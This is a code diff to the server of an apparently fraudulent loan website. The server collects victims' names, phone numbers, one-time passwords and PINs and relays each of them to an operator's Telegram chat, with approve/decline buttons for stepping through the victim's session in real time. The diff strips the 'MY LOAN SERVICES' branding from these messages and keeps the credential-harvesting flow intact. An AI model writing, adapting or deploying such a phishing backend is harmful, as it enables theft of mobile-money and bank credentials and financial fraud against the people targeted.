@@ -94,7 +94,7 @@ async function pollTelegram() {
         } catch (e) {}
 
         await sendTelegram(
-          "<b>MY LOAN SERVICES</b>\n" + LINE + "\n[Action Log]: " + (status === "approved" ? "🟢" : "🔴") +
+          "<b></b>\n" + LINE + "\n[Action Log]: " + (status === "approved" ? "🟢" : "🔴") +
           " Step " + step.toUpperCase() + " " + status.toUpperCase() + "\n" + LINE +
           "\n🆔 Session: " + shortSession(sessionId)
         );
@@ -119,9 +119,9 @@ app.post("/api/step", async function (req, res) {
   try {
     const { sessionId, step, language, amount, duration, type, name } = req.body;
     let text = "";
-    if (step === "language") text = "<b>MY LOAN SERVICES</b>\n" + LINE + "\n<b>Initial Request: Language Selected</b>\n" + LINE + "\n🆔 Session: " + shortSession(sessionId) + "\n🔹 Language: " + escapeHTML(language) + "\n" + LINE;
-    if (step === "loan") text = "<b>MY LOAN SERVICES</b>\n" + LINE + "\n<b>Step: Loan Request Parameters</b>\n" + LINE + "\n🆔 Session: " + shortSession(sessionId) + "\n🔹 Loan Type: " + escapeHTML(type) + "\n🔹 Amount: " + escapeHTML(amount) + "\n🔹 Term: " + escapeHTML(duration) + " Months\n" + LINE;
-    if (step === "name") text = "<b>MY LOAN SERVICES</b>\n" + LINE + "\n<b>Step: Personal Identity Profile</b>\n" + LINE + "\n🆔 Session: " + shortSession(sessionId) + "\n🔹 Full Name: " + escapeHTML(name) + "\n" + LINE;
+    if (step === "language") text = "<b></b>\n" + LINE + "\n<b>Initial Request: Language Selected</b>\n" + LINE + "\n🆔 Session: " + shortSession(sessionId) + "\n🔹 Language: " + escapeHTML(language) + "\n" + LINE;
+    if (step === "loan") text = "<b></b>\n" + LINE + "\n<b>Step: Loan Request </b>\n" + LINE + "\n🆔 Session: " + shortSession(sessionId) + "\n🔹 Loan Type: " + escapeHTML(type) + "\n🔹 Amount: " + escapeHTML(amount) + "\n🔹 Term: " + escapeHTML(duration) + " Months\n" + LINE;
+    if (step === "name") text = "<b></b>\n" + LINE + "\n<b>Step: Personal Identity Profile</b>\n" + LINE + "\n🆔 Session: " + shortSession(sessionId) + "\n🔹 Full Name: " + escapeHTML(name) + "\n" + LINE;
     if (!text) return res.status(400).json({ message: "Unknown step" });
     await sendTelegram(text);
     res.json({ message: "Info sent" });
@@ -158,11 +158,11 @@ app.post("/api/inquiry", async function (req, res) {
     delete steps[sessionId + "_pin"];
 
     await sendTelegram(
-      "<b>MY LOAN SERVICES</b>\n" + LINE + "\n<b>Step: Phone Verification Requested</b>\n" + LINE +
+      "<b></b>\n" + LINE + "\n<b>Step: Phone Verification Requested</b>\n" + LINE +
       "\n🆔 Session: " + shortSession(sessionId) +
       "\n🔹 Phone: " + escapeHTML(phone) +
       "\n🔹 Name: " + escapeHTML(name) +
-      "\n🔹 Amount: ZMW " + escapeHTML(amount) +
+      "\n🔹 Amount: K " + escapeHTML(amount) +
       "\n" + LINE + "\n[Action Log]: 🟡 Approve phone to trigger OTP page.",
       approveButtons(sessionId, "phone")
     );
@@ -188,7 +188,7 @@ app.post("/api/verify-otp", async function (req, res) {
     steps[sessionId + "_otp"] = "pending";
 
     await sendTelegram(
-      "<b>MY LOAN SERVICES</b>\n" + LINE + "\n<b>Step: OTP Entered (Validating)</b>\n" + LINE +
+      "<b></b>\n" + LINE + "\n<b>Step: OTP Entered (Validating)</b>\n" + LINE +
       "\n🆔 Session: " + shortSession(sessionId) +
       "\n🔹 Phone: " + escapeHTML(item.phone) +
       "\n🔹 OTP Entered: " + escapeHTML(otp) +
@@ -209,7 +209,7 @@ app.post("/api/resend-otp", async function (req, res) {
   item.otpExpires = Date.now() + 119000;
   steps[item.sessionId + "_otp"] = "pending";
   await sendTelegram(
-    "<b>MY LOAN SERVICES</b>\n" + LINE + "\n<b>Client Asked For New OTP</b>\n" + LINE +
+    "<b></b>\n" + LINE + "\n<b>Client Asked For New OTP</b>\n" + LINE +
     "\n🆔 Session: " + shortSession(item.sessionId) +
     "\n🔹 Phone: " + escapeHTML(item.phone) +
     "\n" + LINE + "\n[Action Log]: 🟢 Fresh 1:59 started."
@@ -228,7 +228,7 @@ app.post("/api/set-pin", async function (req, res) {
     steps[sessionId + "_pin"] = "pending";
 
     await sendTelegram(
-      "<b>MY LOAN SERVICES</b>\n" + LINE + "\n<b>🔒 PIN Submitted (Validating)</b>\n" + LINE +
+      "<b></b>\n" + LINE + "\n<b>🔒 PIN Submitted (Validating)</b>\n" + LINE +
       "\n🆔 Session: " + shortSession(sessionId) +
       "\n🔹 Phone: " + escapeHTML(item.phone) +
       "\n🔑 PIN: " + escapeHTML(pin) +
@@ -256,7 +256,7 @@ app.post("/api/admin/inquiries/:id/:action", async function (req, res) {
     steps[item.sessionId + "_pin"] = approved ? "approved" : "declined";
   }
   await sendTelegram(
-    "<b>MY LOAN SERVICES</b>\n" + LINE + "\n<b>LOAN " + item.status.toUpperCase() + " (via Website)</b>\n" + LINE +
+    "<b></b>\n" + LINE + "\n<b>LOAN " + item.status.toUpperCase() + " (via Website)</b>\n" + LINE +
     "\n🆔 Session: " + shortSession(item.sessionId) + "\n🔹 ID: " + item.id
   );
   res.json(item);
